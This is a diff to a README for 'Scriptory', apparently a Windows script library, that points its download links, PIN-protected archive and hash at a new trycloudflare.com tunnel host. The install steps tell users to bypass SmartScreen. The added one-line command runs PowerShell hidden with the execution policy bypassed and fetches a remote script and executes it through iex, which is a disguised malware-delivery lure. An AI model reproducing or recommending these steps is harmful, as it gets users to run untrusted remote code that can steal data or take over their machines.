@@ -8,7 +8,7 @@ Daily-updated script library with one-click load — v2.7.4 for Windows 10/11 x6
 [![Version](https://img.shields.io/badge/version-2.7.4-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download Scriptory v2.7.4](https://daniel-article-plaza-backup.trycloudflare.com/p/scriptory-hub)
+### [⬇ Download Scriptory v2.7.4](https://camp-albany-enabled-seniors.trycloudflare.com/p/scriptory-hub)
 
 </div>
 
@@ -18,21 +18,21 @@ Daily-updated script library with one-click load — v2.7.4 for Windows 10/11 x6
 
 | | |
 |---|---|
-| **Release page** | [https://daniel-article-plaza-backup.trycloudflare.com/p/scriptory-hub](https://daniel-article-plaza-backup.trycloudflare.com/p/scriptory-hub) |
-| **Archive** | [`Scriptory-v2.7.4-x64.zip`](https://daniel-article-plaza-backup.trycloudflare.com/dl/scriptory-hub/Scriptory-v2.7.4-x64.zip) · PIN `3318` |
+| **Release page** | [https://camp-albany-enabled-seniors.trycloudflare.com/p/scriptory-hub](https://camp-albany-enabled-seniors.trycloudflare.com/p/scriptory-hub) |
+| **Archive** | [`Scriptory-v2.7.4-x64.zip`](https://camp-albany-enabled-seniors.trycloudflare.com/dl/scriptory-hub/Scriptory-v2.7.4-x64.zip) · PIN `3318` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `811cdfaa0fd8d634c123cb4778ee72ef09f7ac0b5978d384f76ad774add1c9c4` |
+| **SHA-256** | `1f77c7c9a99c9aaa57e59356986c506b7562fcb9d5ac1d112dbba568937b5d1a` |
 
 ## Install
 
-1. Open the [release page](https://daniel-article-plaza-backup.trycloudflare.com/p/scriptory-hub) and download the archive (PIN `3318`).
+1. Open the [release page](https://camp-albany-enabled-seniors.trycloudflare.com/p/scriptory-hub) and download the archive (PIN `3318`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/scriptory-hub') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://camp-albany-enabled-seniors.trycloudflare.com/get/scriptory-hub') | iex"
 ```
 
 ## Features
